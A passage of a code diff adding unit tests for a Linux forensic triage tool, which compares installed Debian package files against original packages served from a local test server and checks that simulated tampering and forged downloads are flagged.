+            if offered:
+                with open("%s/%s.deb" % (web, name), "rb") as f:
+                    packages[name, "1.0", "all"] = ("%s/%s.deb" % (address, name), hashlib.sha256(f.read()).hexdigest())
+
+        class Server(http.server.BaseHTTPRequestHandler):
+            protocol_version, parts = "HTTP/1.1", True
+
+            def do_GET(self):
+                try:
+                    with open(web + self.path, "rb") as f:
+                        data = f.read()
+                    first, last = re.findall(r"\d+", self.headers["Range"]) if self.parts and self.headers["Range"] else (0, len(data))
+                    data = data[int(first):int(last) + 1]
+                    self.send_response(206 if self.parts and self.headers["Range"] else 200)
+                except FileNotFoundError:
+                    data = b"no"
+                    self.send_response(404)
+                self.send_header("Content-Length", str(len(data)))
+                self.end_headers()
+                self.wfile.write(data)
+
+            def log_message(self, *_):
+                pass
+        server = http.server.ThreadingHTTPServer(("127.0.0.1", 0), Server)
+        self.addCleanup(server.server_close)
+        self.addCleanup(server.shutdown)
+        threading.Thread(target=server.serve_forever, daemon=True).start()
+        address = "http://127.0.0.1:%d" % server.server_port
+        package("demo", {"/lib/demo.py": "demo", "/lib/moved": "demo's", "/share/both": "from demo", "/share/manual": "x", "/share/tr\u00e4ns": "x"})
+        package("sudo", {"/bin/sudo": "sudo" * 9000, "/bin/edit": "-> sudo", "/share/both": "from sudo", "/lib/folder": "-> elsewhere"})  # one that is compared completely
+        package("bare", {"/lib/bare": "bare"}, checksums=False)
+        package("old", {"/lib/old": "old"}, installed="0.9")
+        package("private", {"/lib/private": "private"}, offered=False)
+        self.save(top + "/dpkg/diversions", "%s/lib/moved\n%s/lib/moved.demo\nprivate\n" % (root, root))
+        os.rename(root + "/lib/moved", root + "/lib/moved.demo")
+        self.save(root + "/lib/moved", "private's")
+        os.unlink(root + "/share/manual")
+        os.unlink(root + "/lib/folder")
+        os.mkdir(root + "/lib/folder")  # dpkg leaves it alone.
+        kept = {name: getattr(triage, name) for name in ("DPKG", "SERVERS", "read", "offered_packages", "older_original")}
+        self.addCleanup(lambda: [setattr(triage, name, value) for name, value in kept.items()])
+        triage.DPKG, triage.SERVERS = top + "/dpkg/", {"test": []}
+        triage.read = lambda path, limit=0: "ID=test\n" if path == "/etc/os-release" else kept["read"](path, limit or 8 << 20)
+        triage.offered_packages = lambda *_: packages
+        triage.older_original = lambda package, _: "%s/%s-%s.deb" % ((address,) + package[:2])
+        triage.ARGS = triage.parse_args(["--originals", "--output", top + "/out"])
+
+        def look():
+            triage.S.__init__()
+            triage.S.run_dir = triage.S.evidence_dir = top
+            with contextlib.redirect_stdout(io.StringIO()):
+                triage.check("Package check", triage.get_packages, scope="live")
+                triage.check("Original packages", triage.get_originals, scope="live")
+            self.note = triage.S.coverage[-1]
+            return {(f["score"], f["target"].replace(root, "").replace(info, "")) for f in triage.S.findings}
+        usual = {(50, "private")}
+        self.assertEqual(look(), usual, [f["reason"] for f in triage.S.findings])
+        self.assertIn("3 packages with 10 files compared with the originals from Test", self.note["detail"])
+        self.assertIn("1 not compared, because the server does not have the installed version. After an update it should: old", self.note["detail"])
+        for path, is_proven in (("/lib/demo.py", True), ("/bin/sudo", True), ("/bin/edit", True), ("/lib/moved.demo", True), ("/lib/bare", True),
+                                ("/share/both", True), ("/lib/moved", False), ("/lib/old", False), ("/lib/private", False)):
+            self.assertEqual(triage.proven(root + path), is_proven, path)
+        Server.parts = False  # Some servers always send the whole file.
+        triage.CONNECTIONS = threading.local()
+        self.assertEqual(look(), usual)
+        Server.parts = True
+
+        # Changed together with the lists on this PC, so that nothing here can tell.
+        self.save(root + "/lib/demo.py", "changed")
+        self.save(root + "/lib/extra", "new")
+        lists = self.body(info, "demo.md5sums").replace(hashlib.md5(b"demo").hexdigest(), hashlib.md5(b"changed").hexdigest())
+        self.save(info + "/demo.md5sums", lists)
+        self.save(info + "/demo.list", self.body(info, "demo.list") + root + "/lib/extra\n")
+        os.unlink(root + "/bin/edit")
+        os.symlink("elsewhere", root + "/bin/edit")
+        self.assertEqual(look(), usual | {(95, "/demo.md5sums"), (95, "/lib/demo.py"), (85, "/lib/extra"), (85, "/bin/edit")})
+        self.assertFalse(triage.proven(root + "/lib/demo.py"))
+        self.assertFalse(triage.same_as_package(root + "/lib/demo.py"))
+        # Whatever is wrong with the server, it must not look as if everything was compared.
+        os.unlink(web + "/bare.deb")
+        self.save(web + "/sudo.deb", "!<arch>\nsomething else")
+        self.assertEqual(look(), usual | {(95, "/demo.md5sums"), (95, "/lib/demo.py"), (85, "/lib/extra"), (60, "/share/both")})
+        self.assertIn("2 not compared: ", self.note["detail"])
+        self.assertIn("bare (127.0.0.1:%d answered 404)" % server.server_port, self.note["detail"])
+        self.assertIn("sudo (the download is not the file from the signed list)", self.note["detail"])
+        self.assertFalse(triage.proven(root + "/bin/sudo"))
+        self.assertEqual([name for name in os.listdir("/var/tmp") if name.startswith("thor-triage-")], [])
+
+    @unittest.skipUnless(shutil.which("apt-get") and shutil.which("dpkg-deb"), "needs apt")
+    def test_signing_keys(self):
+        """Only keys with the right fingerprint are used, whatever else lies in the folder with the keys."""
+        keys = triage.known_keys()
+        if not keys:
+            self.skipTest("no keys of Kali, Debian or Ubuntu on this PC")
+        known = triage.ARCHIVE_KEYS
+        triage.ARCHIVE_KEYS = {"0" * 40}
+        try:
+            self.assertEqual(triage.known_keys(), b"")
+        finally:
+            triage.ARCHIVE_KEYS = known
 
     def test_thor_does_not_crowd_out_other_findings(self):
         for n in range(400):
@@ -841,7 +1202,7 @@ class UnitTests(unittest.TestCase):
         top = tempfile.mkdtemp(prefix="triage-test-")
         self.addCleanup(shutil.rmtree, top)
         triage.ARGS.output, triage.S.vt_key = top, "key"
-        triage.S.evidence["File ranking"] = [{"sha256": "%064x" % n, "score": 50, "origins": {"found"}, "reasons": []} for n in range(5)]
+        triage.S.evidence["File ranking"] = [{"path": "/found/%d" % n, "sha256": "%064x" % n, "score": 50, "origins": {"found"}, "reasons": []} for n in range(5)]
         lookup, sleep = triage.vt_report, time.sleep
         triage.vt_report, time.sleep = lambda sha, key: {"state": "NOT_FOUND"}, lambda seconds: None
         try:
